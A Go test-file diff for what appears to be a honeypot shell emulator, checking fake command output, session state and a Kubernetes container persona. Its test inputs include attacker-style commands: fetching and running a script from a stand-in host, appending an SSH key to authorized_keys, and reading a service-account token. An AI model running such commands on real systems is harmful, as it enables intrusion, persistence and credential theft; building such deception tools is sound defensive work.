@@ -16,7 +16,7 @@ func TestEmulateCommand(t *testing.T) {
 		{"hostname", "bot", "box", "box\n"},
 		{"cat /etc/hostname", "bot", "box", "box\n"},
 		{"echo ARCH:; cat /dev/null > /tmp/x", "bot", "box", "ARCH:x86_64\n"},
-		{"cd /tmp; pwd", "bot", "box", "/home/bot\n"},
+		{"cd /tmp; pwd", "bot", "box", "/tmp\n"},
 		{"nproc", "bot", "box", "4\n"},
 		{"unknowncmd", "bot", "box", "bash: unknowncmd: command not found\n"},
 		{`echo -e "\x6F\x6B"`, "bot", "box", "ok\n"},
@@ -72,5 +72,60 @@ func TestEmulateCommand(t *testing.T) {
 	}
 	if got := EmulateCommand("echo AAAA | wc -c", "bot", "box", p); got != "5\n" {
 		t.Errorf("wc = %q", got)
+	}
+}
+
+func TestSessionVirtualFSAndState(t *testing.T) {
+	s := NewSession("root", "box", personas[0])
+	steps := []struct{ line, want string }{
+		{"cd /tmp; pwd", "/tmp\n"},
+		{"echo hello > /tmp/x; cat /tmp/x", "hello\n"},
+		{"echo world >> /tmp/x; cat /tmp/x", "hello\nworld\n"},
+		{"export FOO=bar; echo $FOO", "bar\n"},
+		{"false && echo no || echo yes", "yes\n"},
+		{"unknowncmd && echo no", "bash: unknowncmd: command not found\n"},
+		{"test -f /tmp/x && echo exists", "exists\n"},
+		{"mkdir /tmp/d; test -d /tmp/d && echo dir", "dir\n"},
+		{"wget -q http://evil.example.com/a.sh -O /tmp/a.sh; sh /tmp/a.sh; cat /tmp/a.sh", "#!/bin/sh\nexit 0\n"},
+		{"ls /tmp | grep a.sh", "a.sh\n"},
+		{"echo ok 2>/dev/null", "ok\n"},
+		{"echo ok 2>&1", "ok\n"},
+		{"echo ok 1>/tmp/out 2>/dev/null; cat /tmp/out", "ok\n"},
+		{"echo aGVsbG8= | base64 -d > /tmp/dec; cat /tmp/dec", "hello"},
+		{"cp /tmp/dec /tmp/copy; rm /tmp/dec; ls /tmp | grep copy", "copy\n"},
+		{"echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMockKeyMockKeyMockKeyMockKeyMockKeyMockKeyMockKey op@x' >> ~/.ssh/authorized_keys; cat ~/.ssh/authorized_keys", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMockKeyMockKeyMockKeyMockKeyMockKeyMockKeyMockKey op@x\n"},
+	}
+	for _, st := range steps {
+		if got := s.Emulate(st.line); got != st.want {
+			t.Errorf("Emulate(%q) = %q, want %q", st.line, got, st.want)
+		}
+	}
+}
+
+func TestSessionContainerPersona(t *testing.T) {
+	var k8s Persona
+	for _, p := range personas {
+		if p.Container == "kube" {
+			k8s = p
+		}
+	}
+	if k8s.Name == "" {
+		t.Fatal("no kube persona")
+	}
+	s := NewSession("root", "", k8s)
+	if got := s.Emulate("hostname"); got != k8s.Hostname+"\n" {
+		t.Fatalf("hostname = %q", got)
+	}
+	if got := s.Emulate("test -f /.dockerenv && echo yes"); got != "yes\n" {
+		t.Fatalf("dockerenv = %q", got)
+	}
+	if got := s.Emulate("cat /proc/1/cgroup"); !strings.Contains(got, "kubepods") {
+		t.Fatalf("cgroup = %q", got)
+	}
+	if got := s.Emulate("cat /run/secrets/kubernetes.io/serviceaccount/token"); !strings.HasPrefix(got, "eyJhbGci") {
+		t.Fatalf("token = %q", got)
+	}
+	if got := s.Emulate("cat /run/secrets/kubernetes.io/serviceaccount/namespace"); got != "default\n" {
+		t.Fatalf("namespace = %q", got)
 	}
 }
